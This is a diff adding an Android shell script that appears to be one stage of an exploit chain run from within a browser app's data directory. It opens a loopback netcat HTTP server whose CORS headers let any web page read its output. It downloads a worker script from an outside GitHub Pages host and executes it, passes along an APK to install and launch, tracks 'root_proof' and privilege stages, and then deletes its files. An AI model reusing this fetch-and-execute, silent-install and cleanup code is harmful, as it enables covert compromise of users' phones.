@@ -1,0 +1,299 @@
+#!/system/bin/sh
+# Item 16 iteration 26: listener-first Hello collector.
+#
+# The loopback result listener starts before any mkdir, file cleanup, download,
+# state write, or worker launch. It uses the iteration-21 proven background
+# toybox timeout+nc pattern without a session-leader wrapper. State and result bodies prefer
+# browser app data and fall back to /sdcard/Download, with a per-run token so
+# stale files from earlier runs are never served.
+
+T=/system/bin/toybox
+BASE="https://bbingocn.github.io/p"
+HELLO_APK_URL="https://bbingocn.github.io/p/hello26.apk"
+HELLO_APK_UA="Mozilla/5.0 (Linux; Android 12; G01) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36"
+HELLO_APK_PACKAGE="com.xp.securityhello"
+HELLO_APK_ACTIVITY="com.xp.securityhello.MainActivity"
+HELLO_APK_SHA="9856ed36d201435b88c211ff94cb938497cf6cde710aac608bd78d99e3e6066b"
+EXPECTED_WORKER_SHA="b92d7ab79f4ecc5597e5b739ed462218551450e04dff8a66579389e11eb7637d"
+PORT=39087
+LIFETIME=90
+APP="/data/data/com.xp.xpbrowser"
+SD="/sdcard/Download"
+START_S=$(date +%s 2>/dev/null)
+case "$START_S" in ''|*[!0-9]*) START_S=0 ;; esac
+if [ "$START_S" -gt 0 ]; then
+  COLLECTED_MS="${START_S}000"
+else
+  COLLECTED_MS=0
+fi
+RUN_TOKEN="$$-${START_S}"
+STATE_DIR=""
+
+jstr() {
+  V=$1
+  V=${V//\\/\\\\}
+  V=${V//\"/\\\"}
+  V=${V//$'\r'/ }
+  V=${V//$'\n'/ }
+  V=${V//$'\t'/ }
+  printf '"%s"' "$V"
+}
+
+jnum() {
+  case "$1" in
+    ''|*[!0-9]*) printf 'null' ;;
+    *) printf '%s' "$1" ;;
+  esac
+}
+
+sha_file() {
+  "$T" sha256sum "$1" 2>/dev/null | "$T" cut -d' ' -f1 | "$T" head -n 1 | "$T" tr -d '\r\n'
+}
+
+failure_text() {
+  case "$1" in
+    worker_download_failed|worker_sha_mismatch|worker_syntax_error) printf '%s' 'Hello worker 下载、校验或解析失败（监听器已返回结构化错误）' ;;
+    collector_state_unavailable) printf '%s' 'collector 状态路径不可写（监听器已返回结构化错误）' ;;
+    *) printf '%s' 'collector 启动阶段失败（监听器已返回结构化错误）' ;;
+  esac
+}
+
+set_progress() {
+  [ -n "$STATE_DIR" ] || return 0
+  TMP="$STATE_DIR/.q26_progress.$$"
+  if printf '%s|%s\n' "$RUN_TOKEN" "$1" > "$TMP" 2>/dev/null && "$T" mv "$TMP" "$STATE_DIR/.q26_progress" 2>/dev/null; then
+    return 0
+  fi
+  "$T" rm -f "$TMP" 2>/dev/null || true
+  return 1
+}
+
+write_failure() {
+  CODE=$1
+  DETAIL=$2
+  REASON=$(failure_text "$CODE")
+  BODY_JSON=$(printf '{"protocol":"xp5-diag-26","iteration":26,"ok":true,"success":false,"failure_reason":%s,"failure_code":%s,"failure_detail":%s,"collected_at_ms":%s,"run_token":%s,"state_dir":%s,"hello_launch_at_ms":0,"hello_auto_open_ms":0,"execution":{},"system":{},"policy":{},"paths":{},"tools":{},"network":{},"delivery":{},"privilege26":{},"hello":{},"script":{"version":"26-collector","result_port":39087,"listener_lifetime_s":90,"cleanup_rc":1}}' \
+    "$(jstr "$REASON")" "$(jstr "$CODE")" "$(jstr "$DETAIL")" "$(jnum "$COLLECTED_MS")" "$(jstr "$RUN_TOKEN")" "$(jstr "$STATE_DIR")")
+  WROTE=0
+  for D in "$APP" "$SD"; do
+    TMP="$D/.q26_body.$$.tmp"
+    if printf '%s' "$BODY_JSON" > "$TMP" 2>/dev/null && "$T" mv "$TMP" "$D/.q26_body.json" 2>/dev/null; then
+      RTMP="$D/.q26_ready.$$"
+      printf '%s' "$RUN_TOKEN" > "$RTMP" 2>/dev/null && "$T" mv "$RTMP" "$D/.q26_ready" 2>/dev/null || true
+      WROTE=1
+    else
+      "$T" rm -f "$TMP" 2>/dev/null || true
+    fi
+  done
+  set_progress "failure|$CODE|$DETAIL"
+  [ "$WROTE" -eq 1 ]
+}
+
+cleanup_after_served() {
+  (
+    SEEN=0
+    N=0
+    while [ "$SEEN" -eq 0 ] && [ "$N" -lt 300 ]; do
+      for F in "$APP/.q26_served" "$SD/.q26_served"; do
+        V=$("$T" cat "$F" 2>/dev/null | "$T" tr -d ' \r\n')
+        if [ "$V" = "$RUN_TOKEN" ]; then
+          SEEN=1
+          break
+        fi
+      done
+      [ "$SEEN" -eq 1 ] && break
+      "$T" sleep 0.1
+      N=$((N + 1))
+    done
+    "$T" sleep 2 2>/dev/null || true
+    "$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+    for D in "$APP" "$SD"; do
+      "$T" rm -f "$D/.q26_body.json" "$D/.q26_body_"*".tmp" "$D/.q26_ready" \
+        "$D/.q26_ready."*".tmp" "$D/.q26_served" "$D/.q26_progress" "$D/.q26_progress."*".tmp" \
+        "$D/.q26_post.json" "$D/.q26_worker.log" \
+        "$D/.q26_dex.out" "$D/.q26_dex_progress" "$D/.q26_dex_token" \
+        "$D/.q26_listener.pid" "$D/.q26_worker_"*".sh" 2>/dev/null || true
+      "$T" rm -rf "$D"/.q26w_* "$D"/.q26e_* 2>/dev/null || true
+    done
+  ) </dev/null >/dev/null 2>&1 &
+}
+
+# The server command is built in memory only and contains no filesystem write.
+SERVER_CMD='t=/system/bin/toybox
+IFS= read -r REQ
+H="Access-Control-Allow-Origin: *\r\nAccess-Control-Allow-Private-Network: true\r\nAccess-Control-Allow-Methods: GET, OPTIONS\r\nAccess-Control-Allow-Headers: *\r\nCache-Control: no-store\r\n"
+if [ "${REQ%% *}" = "OPTIONS" ]; then
+  OB="{\"protocol\":\"xp5-diag-26-options\",\"iteration\":26,\"ok\":true}"
+  OL=$(printf "%s" "$OB" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n%s" "$OL" "$OB"
+  exit 0
+fi
+A=/data/data/com.xp.xpbrowser
+D=/sdcard/Download
+TOKEN=@RUN_TOKEN@
+START=@START_S@
+BODY=""
+SERVED=""
+if [ -f "$A/.q26_ready" ] && [ "$("$t" cat "$A/.q26_ready" 2>/dev/null | "$t" tr -d " \r\n")" = "$TOKEN" ] && [ -f "$A/.q26_body.json" ]; then
+  BODY="$A/.q26_body.json"
+  SERVED="$A/.q26_served"
+elif [ -f "$D/.q26_ready" ] && [ "$("$t" cat "$D/.q26_ready" 2>/dev/null | "$t" tr -d " \r\n")" = "$TOKEN" ] && [ -f "$D/.q26_body.json" ]; then
+  BODY="$D/.q26_body.json"
+  SERVED="$D/.q26_served"
+fi
+if [ -n "$BODY" ]; then
+  L=$("$t" wc -c < "$BODY" 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n" "$L"
+  "$t" cat "$BODY" 2>/dev/null
+  STMP="$SERVED.$$"
+  printf "%s" "$TOKEN" > "$STMP" 2>/dev/null && "$t" mv "$STMP" "$SERVED" 2>/dev/null || true
+  exit 0
+fi
+P=""
+for F in "$A/.q26_progress" "$D/.q26_progress"; do
+  V=$("$t" cat "$F" 2>/dev/null | "$t" tr -d "\r\n")
+  T0=${V%%|*}
+  if [ "$T0" = "$TOKEN" ]; then
+    P=${V#*|}
+    case "$P" in
+      assets|dex_start|window|downloading|verifying|installing|installed|root_proof|result_ready|failure\|*) break ;;
+      *) P="" ;;
+    esac
+  fi
+done
+DP=""
+for Q in "$A" "$D"; do
+  DT=$("$t" cat "$Q/.q26_dex_token" 2>/dev/null | "$t" tr -d " \r\n")
+  if [ "$DT" = "$TOKEN" ] && [ -f "$Q/.q26_dex_progress" ]; then
+    X=$("$t" cat "$Q/.q26_dex_progress" 2>/dev/null | "$t" tr -d "\r\n")
+    case "$X" in
+      downloading|verifying|installing|installed|root_proof) DP="$X" ;;
+    esac
+    [ -n "$DP" ] && break
+  fi
+done
+if [ -n "$DP" ]; then
+  P="$DP"
+fi
+if [ -z "$P" ]; then
+  NOW=$("$t" date +%s 2>/dev/null)
+  case "$NOW" in ""|*[!0-9]*) NOW=$START ;; esac
+  AGE=$((NOW - START))
+  STATES=0
+  for F in "$A/.q26_progress" "$D/.q26_progress" "$A/.q26_ready" "$D/.q26_ready" \
+      "$A/.q26_dex_token" "$D/.q26_dex_token" "$A"/.q26_worker_*.sh "$D"/.q26_worker_*.sh; do
+    [ -f "$F" ] && STATES=1
+  done
+  if [ "$AGE" -ge 20 ] && [ "$STATES" -eq 0 ]; then
+    FB="{\"protocol\":\"xp5-diag-26\",\"iteration\":26,\"ok\":true,\"success\":false,\"failure_reason\":\"collector 启动失败：app data 与 Download 均不可写（监听器已启动）\",\"failure_code\":\"collector_state_unavailable\",\"failure_detail\":\"listener started before state selection; neither state path accepted the run token\",\"collected_at_ms\":0,\"run_token\":\"$TOKEN\",\"state_dir\":\"\",\"hello_launch_at_ms\":0,\"hello_auto_open_ms\":0,\"execution\":{},\"system\":{},\"policy\":{},\"paths\":{},\"tools\":{},\"network\":{},\"delivery\":{},\"privilege26\":{},\"hello\":{},\"script\":{\"version\":\"26-collector\",\"result_port\":39087,\"listener_lifetime_s\":90,\"cleanup_rc\":1}}"
+    FL=$(printf "%s" "$FB" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+    printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n" "$FL"
+    printf "%s" "$FB"
+    STMP="$A/.q26_served.$$"
+    printf "%s" "$TOKEN" > "$STMP" 2>/dev/null && "$t" mv "$STMP" "$A/.q26_served" 2>/dev/null \
+      || printf "%s" "$TOKEN" > "$D/.q26_served" 2>/dev/null || true
+    exit 0
+  fi
+  P=starting
+fi
+P_PREFIX=${P%%|*}
+if [ "$P_PREFIX" = "failure" ]; then
+  REST=${P#failure|}
+  CODE=${REST%%|*}
+  case "$CODE" in ""|*[!A-Za-z0-9_.-]*) CODE=collector_failure ;; esac
+  FB="{\"protocol\":\"xp5-diag-26\",\"iteration\":26,\"ok\":true,\"success\":false,\"failure_reason\":\"collector 启动阶段失败（监听器已返回结构化错误）\",\"failure_code\":\"@FAIL_CODE@\",\"failure_detail\":\"early failure delivered over loopback HTTP by the active listener\",\"collected_at_ms\":0,\"run_token\":\"$TOKEN\",\"state_dir\":\"\",\"hello_launch_at_ms\":0,\"hello_auto_open_ms\":0,\"execution\":{},\"system\":{},\"policy\":{},\"paths\":{},\"tools\":{},\"network\":{},\"delivery\":{},\"privilege26\":{},\"hello\":{},\"script\":{\"version\":\"26-collector\",\"result_port\":39087,\"listener_lifetime_s\":90,\"cleanup_rc\":1}}"
+  FB=${FB//@FAIL_CODE@/$CODE}
+  FL=$(printf "%s" "$FB" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n" "$FL"
+  printf "%s" "$FB"
+  STMP="$A/.q26_served.$$"
+  printf "%s" "$TOKEN" > "$STMP" 2>/dev/null && "$t" mv "$STMP" "$A/.q26_served" 2>/dev/null \
+    || printf "%s" "$TOKEN" > "$D/.q26_served" 2>/dev/null || true
+  exit 0
+fi
+case "$P" in
+  assets|dex_start|window|downloading|verifying|installing|installed|root_proof|result_ready) ;;
+  *) P=starting ;;
+esac
+PBODY="{\"protocol\":\"xp5-diag-26-progress\",\"iteration\":26,\"ok\":true,\"listener\":true,\"stage\":\"$P\"}"
+PL=$(printf "%s" "$PBODY" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n%s" "$PL" "$PBODY"'
+
+SERVER_CMD=${SERVER_CMD//@RUN_TOKEN@/$RUN_TOKEN}
+SERVER_CMD=${SERVER_CMD//@START_S@/$START_S}
+
+# Ensure a stale listener from an earlier run cannot silently occupy the port.
+"$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+"$T" sleep 0.3 2>/dev/null || true
+
+# Q26_LISTENER_START: mandatory first side effect; no mkdir/download/write yet.
+( "$T" timeout "$LIFETIME" "$T" nc -s 127.0.0.1 -p "$PORT" -L /system/bin/sh -c "$SERVER_CMD" </dev/null >/dev/null 2>&1 & )
+"$T" sleep 0.25 2>/dev/null || true
+
+# Q26_POST_LISTENER_BEGIN: cleanup, state selection, download, and worker only.
+for D in "$APP" "$SD"; do
+  "$T" rm -f "$D/.q26_body.json" "$D/.q26_body_"*".tmp" "$D/.q26_ready" \
+    "$D/.q26_ready."*".tmp" "$D/.q26_served" "$D/.q26_served."*".tmp" \
+    "$D/.q26_progress" "$D/.q26_progress."*".tmp" "$D/.q26_post.json" "$D/.q26_worker.log" \
+    "$D/.q26_dex.out" "$D/.q26_dex_progress" "$D/.q26_dex_token" \
+    "$D/.q26_listener.pid" "$D/.q26_worker_"*".sh" 2>/dev/null || true
+  "$T" rm -rf "$D"/.q26w_* "$D"/.q26e_* 2>/dev/null || true
+done
+
+for D in "$APP" "$SD"; do
+  PTMP="$D/.q26_progress.$$"
+  if { printf '%s|starting\n' "$RUN_TOKEN" > "$PTMP"; } 2>/dev/null \
+      && "$T" mv "$PTMP" "$D/.q26_progress" 2>/dev/null; then
+    STATE_DIR="$D"
+    break
+  fi
+  "$T" rm -f "$PTMP" 2>/dev/null || true
+done
+
+if [ -z "$STATE_DIR" ]; then
+  # The listener itself will return collector_state_unavailable after 20 s.
+  (
+    "$T" sleep 92 2>/dev/null || true
+    "$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+  ) </dev/null >/dev/null 2>&1 &
+  exit 0
+fi
+
+WORKER="$STATE_DIR/.q26_worker_$$.sh"
+curl -sS --max-time 30 --fail -o "$WORKER" "$BASE/w26" >/dev/null 2>&1
+WORKER_DL_RC=$?
+WORKER_SHA=""
+[ "$WORKER_DL_RC" -eq 0 ] && WORKER_SHA=$(sha_file "$WORKER")
+WORKER_SHA_OK=0
+[ -n "$WORKER_SHA" ] && [ "$WORKER_SHA" = "$EXPECTED_WORKER_SHA" ] && WORKER_SHA_OK=1
+
+if [ "$WORKER_DL_RC" -ne 0 ]; then
+  write_failure "worker_download_failed" "collector could not download $BASE/w26 (rc=$WORKER_DL_RC; state_dir=$STATE_DIR)"
+  cleanup_after_served
+  exit 0
+fi
+if [ "$WORKER_SHA_OK" -ne 1 ]; then
+  write_failure "worker_sha_mismatch" "worker sha256=$WORKER_SHA expected=$EXPECTED_WORKER_SHA (state_dir=$STATE_DIR)"
+  cleanup_after_served
+  exit 0
+fi
+if ! /system/bin/sh -n "$WORKER" 2>/dev/null; then
+  write_failure "worker_syntax_error" "worker script failed /system/bin/sh -n (state_dir=$STATE_DIR)"
+  cleanup_after_served
+  exit 0
+fi
+
+export Q26_BASE="$BASE"
+export Q26_STATE_DIR="$STATE_DIR"
+export Q26_RUN_TOKEN="$RUN_TOKEN"
+export Q26_WORKER_SCRIPT="$WORKER"
+export Q26_HELLO_APK_URL="$HELLO_APK_URL"
+export Q26_HELLO_APK_SHA="$HELLO_APK_SHA"
+export Q26_HELLO_APK_UA="$HELLO_APK_UA"
+export Q26_HELLO_APK_PACKAGE="$HELLO_APK_PACKAGE"
+export Q26_HELLO_APK_ACTIVITY="$HELLO_APK_ACTIVITY"
+export Q26_PORT="$PORT"
+export Q26_LISTENER_LIFETIME="$LIFETIME"
+
+( /system/bin/sh "$WORKER" </dev/null >"$STATE_DIR/.q26_worker.log" 2>&1 & )
+exit 0
